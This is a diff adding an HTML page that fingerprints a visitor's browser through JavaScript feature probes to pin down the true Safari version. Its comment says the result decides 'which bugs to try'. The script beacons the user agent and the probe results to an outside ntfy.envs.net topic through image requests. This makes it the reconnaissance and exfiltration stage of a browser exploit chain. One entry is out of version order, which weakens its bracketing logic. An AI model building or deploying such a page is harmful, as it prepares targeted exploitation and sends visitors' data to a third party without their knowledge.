@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>fp</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:13px/1.45 monospace;padding:10px}
+  #big{font:18px/1.35 monospace;font-weight:700;white-space:pre-wrap;word-break:break-all}
+  #log{color:#9a85b8;font-size:10px;white-space:pre-wrap;margin-top:10px}
+</style>
+</head>
+<body>
+<div id="big">fp starting…</div>
+<div id="log"></div>
+<script>
+// The UA claims AppleWebKit/605.1.15, but structuredClone (Safari 15.4) exists,
+// so the string is spoofed. These probes map features to Safari versions; the
+// newest feature present gives the vintage, which decides which bugs to try.
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var logEl = document.getElementById("log");
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var seq = 0;
+  function send(line) {
+    seq++;
+    var t = "FP " + seq + " " + line;
+    try { var img = new Image(); img.src = "https://ntfy.envs.net/" + TOPIC + "/publish?message=" + encodeURIComponent(t); } catch (e) {}
+    try { console.log("[FP] " + t); } catch (e) {}
+    logEl.textContent += t + "\n";
+  }
+  function has(fn) { try { return fn() ? 1 : 0; } catch (e) { return 0; } }
+  function isFn(path) {
+    try {
+      var parts = path.split(".");
+      var o = window;
+      for (var i = 0; i < parts.length - 1; i++) { o = o[parts[i]]; if (!o) return 0; }
+      return typeof o[parts[parts.length - 1]] === "function" ? 1 : 0;
+    } catch (e) { return 0; }
+  }
+
+  var F = [
+    // [name, safari version that introduced it, present]
+    ["optChain", "13.1", has(function () { return eval("({})?.a") === undefined; })],
+    ["bigint", "14", has(function () { return typeof BigInt === "function"; })],
+    ["weakref", "14.1", has(function () { return typeof WeakRef === "function"; })],
+    ["segmenter", "14.1", has(function () { return typeof Intl !== "undefined" && !!Intl.Segmenter; })],
+    ["at", "15.4", isFn("Array.prototype.at")],
+    ["hasOwn", "15.4", isFn("Object.hasOwn")],
+    ["findLast", "15.4", isFn("Array.prototype.findLast")],
+    ["errCause", "15.4", has(function () { return "cause" in new Error("x", { cause: 1 }); })],
+    ["structuredClone", "15.4", has(function () { return typeof structuredClone === "function"; })],
+    ["toSorted", "16", isFn("Array.prototype.toSorted")],
+    ["toReversed", "16", isFn("Array.prototype.toReversed")],
+    ["arrWith", "16", isFn("Array.prototype.with")],
+    ["setUnion", "17", isFn("Set.prototype.union")],
+    ["canParse", "17", isFn("URL.canParse")],
+    ["isWellFormed", "17", isFn("String.prototype.isWellFormed")],
+    ["regexpV", "17", has(function () { new RegExp("[a&&b]", "v"); return true; })],
+    ["fromAsync", "16.4", isFn("Array.fromAsync")],
+    ["promiseWithResolvers", "17.4", isFn("Promise.withResolvers")],
+    ["groupBy", "17.4", isFn("Object.groupBy")],
+    ["iteratorHelpers", "18", has(function () { return typeof Iterator === "function" && isFn("Iterator.prototype.map"); })],
+  ];
+
+  var present = [], missing = [];
+  for (var i = 0; i < F.length; i++) (F[i][2] ? present : missing).push(F[i][0] + "@" + F[i][1]);
+
+  send("START ua=" + navigator.userAgent.slice(0, 80));
+  send("HAVE " + present.join(","));
+  send("MISS " + missing.join(","));
+
+  // newest present / oldest missing bracket the true version
+  var newest = present.length ? present[present.length - 1] : "none";
+  var oldestMissing = missing.length ? missing[0] : "none";
+  send("BRACKET newest=" + newest + " oldestMissing=" + oldestMissing);
+
+  big.textContent = "fp\nHAVE: " + present.join(" ") + "\nMISS: " + missing.join(" ");
+  send("DONE");
+})();
+</script>
+</body>
+</html>
